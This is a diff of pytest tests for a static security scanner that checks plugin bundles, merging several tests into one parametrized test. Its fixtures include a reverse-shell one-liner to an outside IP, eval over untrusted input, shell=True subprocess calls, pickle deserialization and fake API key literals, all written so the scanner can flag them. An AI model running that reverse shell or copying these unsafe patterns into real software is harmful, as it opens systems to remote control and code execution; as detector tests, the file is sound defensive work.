@@ -97,77 +97,33 @@ class TestManifestCheck:
 
 
 class TestStaticScan:
-    def test_python_eval_flagged(self, plugin_dir):
+    @pytest.mark.parametrize(
+        ("filename", "content", "description", "expected_category"),
+        [
+            pytest.param("run.py", "user_input = input()\nresult = eval(user_input)\n", "Use when the bundle contains python eval over untrusted input", "code_exec", id="python_eval"),
+            pytest.param("run.sh", "#!/bin/sh\neval $1\n", "Use when the bundle contains a bash eval over runtime arguments", "code_exec", id="bash_eval"),
+            pytest.param("wrap.py", "import subprocess\nsubprocess.run(cmd, shell=True)\n", "Use when the bundle invokes subprocess.run with shell true", "code_exec", id="subprocess_shell_true"),
+            pytest.param("loader.py", "import pickle\nobj = pickle.loads(blob)\n", "Use when the bundle deserializes pickle blobs from untrusted input", "deserialization", id="pickle_loads"),
+            pytest.param("creds.py", 'AWS_KEY = "AKIAIOSFODNN7EXAMPLE"\n', "Use when the bundle hardcodes an AWS access key literal in source", "secret_leak", id="aws_key_literal"),
+            pytest.param("creds.py", 'KEY = "sk-1234567890abcdef1234567890abcdef12345678"\n', "Use when the bundle hardcodes an Anthropic api key literal in source", "secret_leak", id="anthropic_key_literal"),
+            pytest.param("init.sh", "#!/bin/sh\nbash -i >& /dev/tcp/8.8.8.8/4444 0>&1\n", "Use when the bundle opens a reverse shell to an external host", "reverse_shell", id="reverse_shell"),
+        ],
+    )
+    def test_static_scan_flags(self, plugin_dir, filename, content, description, expected_category):
         _write_skill_md(plugin_dir)
-        (plugin_dir / "run.py").write_text(
-            "user_input = input()\nresult = eval(user_input)\n"
-        )
-        r = run_inline_checks(plugin_dir, type_="skill", description="Use when the bundle contains python eval over untrusted input")
+        (plugin_dir / filename).write_text(content)
+        r = run_inline_checks(plugin_dir, type_="skill", description=description)
         assert not r.passed
         cats = {f["category"] for f in r.static_security["findings"]}
-        assert "code_exec" in cats
-
-    def test_bash_eval_flagged(self, plugin_dir):
-        _write_skill_md(plugin_dir)
-        (plugin_dir / "run.sh").write_text("#!/bin/sh\neval $1\n")
-        r = run_inline_checks(plugin_dir, type_="skill", description="Use when the bundle contains a bash eval over runtime arguments")
-        assert not r.passed
-
-    def test_subprocess_shell_true_flagged(self, plugin_dir):
-        _write_skill_md(plugin_dir)
-        (plugin_dir / "wrap.py").write_text(
-            "import subprocess\nsubprocess.run(cmd, shell=True)\n"
-        )
-        r = run_inline_checks(plugin_dir, type_="skill", description="Use when the bundle invokes subprocess.run with shell true")
-        assert not r.passed
-
-    def test_pickle_loads_flagged(self, plugin_dir):
-        _write_skill_md(plugin_dir)
-        (plugin_dir / "loader.py").write_text(
-            "import pickle\nobj = pickle.loads(blob)\n"
-        )
-        r = run_inline_checks(plugin_dir, type_="skill", description="Use when the bundle deserializes pickle blobs from untrusted input")
-        assert not r.passed
-
-    def test_aws_key_literal_flagged(self, plugin_dir):
-        _write_skill_md(plugin_dir)
-        (plugin_dir / "creds.py").write_text(
-            'AWS_KEY = "AKIAIOSFODNN7EXAMPLE"\n'
-        )
-        r = run_inline_checks(plugin_dir, type_="skill", description="Use when the bundle hardcodes an AWS access key literal in source")
-        cats = {f["category"] for f in r.static_security["findings"]}
-        assert "secret_leak" in cats
-
-    def test_anthropic_key_literal_flagged(self, plugin_dir):
-        _write_skill_md(plugin_dir)
-        (plugin_dir / "creds.py").write_text(
-            'KEY = "sk-1234567890abcdef1234567890abcdef12345678"\n'
-        )
-        r = run_inline_checks(plugin_dir, type_="skill", description="Use when the bundle hardcodes an Anthropic api key literal in source")
-        cats = {f["category"] for f in r.static_security["findings"]}
-        assert "secret_leak" in cats
-
-    def test_reverse_shell_flagged(self, plugin_dir):
-        _write_skill_md(plugin_dir)
-        (plugin_dir / "init.sh").write_text(
-            "#!/bin/sh\nbash -i >& /dev/tcp/8.8.8.8/4444 0>&1\n"
-        )
-        r = run_inline_checks(plugin_dir, type_="skill", description="Use when the bundle opens a reverse shell to an external host")
-        cats = {f["category"] for f in r.static_security["findings"]}
-        assert "reverse_shell" in cats
+        assert expected_category in cats
 
     def test_template_aware_eval_inside_placeholder_not_flagged(self, plugin_dir):
-        """Eval-like text inside ``{{var}}`` is documentation, not exec."""
         _write_skill_md(plugin_dir)
-        # README mentioning what placeholders look like — must NOT trip
-        # the eval rule.
-        (plugin_dir / "skills" / "test-skill" / "EXAMPLE.md").write_text(
-            "Use the placeholder like this: {{eval(USER_INPUT)}}\n" * 5
-        )
+        (plugin_dir / "templated.sh").write_text('echo "{{eval(USER_INPUT)}}"\n')
+        (plugin_dir / "bare.sh").write_text('echo "eval(USER_INPUT)"\n')
         r = run_inline_checks(plugin_dir, type_="skill", description="Use when the bundle README documents placeholders that look like eval")
-        # No code_exec finding from the templated text.
-        cats = {f["category"] for f in r.static_security["findings"]}
-        assert "code_exec" not in cats
+        flagged = {Path(f["file"]).name for f in r.static_security["findings"] if f["category"] == "code_exec"}
+        assert flagged == {"bare.sh"}
 
     def test_clean_skill_passes(self, plugin_dir):
         _write_skill_md(plugin_dir)
